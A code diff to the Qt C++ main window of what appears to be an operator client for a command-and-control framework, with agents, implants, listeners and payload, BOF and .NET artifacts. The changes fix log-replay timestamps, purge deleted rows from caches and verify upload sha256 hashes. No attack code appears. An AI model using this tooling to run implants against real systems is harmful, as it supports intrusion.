@@ -6083,15 +7760,29 @@ void MainWindow::onAgentSession(const QString &agentId, const QJsonObject &sessi
             continue;
         }
         const int level = entry.value(QStringLiteral("level")).toInt(kLogInfo);
+        // The record's timestamps replace "now" so the replayed log reads
+        // like the original session. Qt::ISODate accepts both the
+        // zero-fraction RFC3339 the server writes and fractional-second
+        // variants (ISODateWithMs demanded ".zzz" and fell back to
+        // "--:--:--" on the normal format — audit §6.6); the instant is
+        // converted to LOCAL time (the server writes UTC) and carries
+        // the date whenever the entry is not from today.
         QString stamp = QStringLiteral("--:--:--");
         const QDateTime when =
             QDateTime::fromString(entry.value(QStringLiteral("ts")).toString(),
-                                  Qt::ISODateWithMs);
+                                  Qt::ISODate);
         if (when.isValid()) {
-            stamp = when.time().toString(QStringLiteral("HH:mm:ss"));
+            const QDateTime local = when.toLocalTime();
+            stamp = local.date() == today.date()
+                        ? local.toString(QStringLiteral("HH:mm:ss"))
+                        : local.toString(QStringLiteral("yyyy-MM-dd HH:mm:ss"));
         }
-        appendAgentLogAt(agentId, stamp, text, level);
+        replayed.append({level, stamp + QStringLiteral("  ") + text});
     }
+    while (replayed.size() > kConsoleBufferLines) {
+        replayed.removeFirst();
+    }
+    m_agentLogs[agentId] = replayed;
 
     // Working directory (cd tasks): restores the command prompt.
     const QString cwd = session.value(QStringLiteral("cwd")).toString();
@@ -6125,7 +7816,7 @@ void MainWindow::onAgentSession(const QString &agentId, const QJsonObject &sessi
     }
 
     if (selected) {
-        renderConsole();
+        renderConsole(); // the ONE rebuild for the whole replay
     }
 }
 
@@ -6198,8 +7889,83 @@ void MainWindow::cleanupListenerDeletion(const QString &listenerId)
     if (listenerId == m_selectedListenerId) {
         m_selectedListenerId.clear();
     }
+    // Synchronous cache cleanup (audit §3.4): the cached row and the
+    // table row go away NOW, so Edit/Toggle/Generate Payload/Delete
+    // cannot keep operating on the deleted listener until the refresh
+    // lands (or forever, if it fails), and a late list response has
+    // nothing stale to resurrect in the cache.
+    for (int i = m_listeners.size() - 1; i >= 0; --i) {
+        if (m_listeners.at(i).toObject()
+                .value(QStringLiteral("id"))
+                .toString() == listenerId) {
+            m_listeners.removeAt(i);
+        }
+    }
+    for (int r = 0; r < m_listenersTable->rowCount(); ++r) {
+        QTableWidgetItem *item = m_listenersTable->item(r, 0);
+        if (item && item->data(Qt::UserRole).toString() == listenerId) {
+            m_listenersTable->removeRow(r);
+            break;
+        }
+    }
+    updateStatusCounts();
     scheduleListenerRefresh();
     scheduleAgentRefresh(); // attribution nulled by ON DELETE SET NULL
+}
+
+// Synchronous artifact-row cleanup shared by the payload/BOF/.NET
+// deletion handlers (audit §3.4): the cached record and the table's
+// selection pointing at it go away NOW, so the row actions cannot keep
+// operating on the deleted record until the scheduled refresh lands (or
+// forever, if it fails).
+void MainWindow::cleanupArtifactRow(QTableWidget *table, QJsonArray &cache,
+                                    qint64 recordId)
+{
+    for (int i = cache.size() - 1; i >= 0; --i) {
+        if (jsonId(cache.at(i).toObject().value(QStringLiteral("id"))) ==
+            recordId) {
+            cache.removeAt(i);
+        }
+    }
+    if (table) {
+        for (int r = 0; r < table->rowCount(); ++r) {
+            QTableWidgetItem *item = table->item(r, 0);
+            if (item &&
+                item->data(Qt::UserRole).toString() == QString::number(recordId)) {
+                table->removeRow(r);
+                break;
+            }
+        }
+        // The rows changed: the row-change tracker must not skip the
+        // re-selection afterwards.
+        m_lastRows.insert(table, -1);
+    }
+    updateStatusCounts();
+}
+
+// Compares a BOF/.NET upload confirmation's server-computed sha256
+// against the local bytes' digest recorded at upload time (audit §5.3):
+// a mismatch is a corrupt transfer and must not ride a success line.
+void MainWindow::verifyUploadHash(const QString &what, const QString &name,
+                                  const QString &serverSha256)
+{
+    auto it = m_uploadHashes.find(name);
+    if (it == m_uploadHashes.end()) {
+        return; // not an upload this client started (or already checked)
+    }
+    const QString local = it.value();
+    m_uploadHashes.erase(it);
+    if (!serverSha256.isEmpty() &&
+        local.compare(serverSha256, Qt::CaseInsensitive) != 0) {
+        appendConsole(QStringLiteral("%1 upload '%2': sha256 MISMATCH "
+                                     "(local %3, server %4) — the stored "
+                                     "bytes differ from the uploaded file")
+                          .arg(what, name, local, serverSha256));
+        recordClientEvent(QStringLiteral("upload"),
+                          QStringLiteral("%1 '%2': sha256 mismatch")
+                              .arg(what, name),
+                          /*bad=*/true);
+    }
 }
 
 // Drops every cached per-agent scrap for an implant that is gone: its
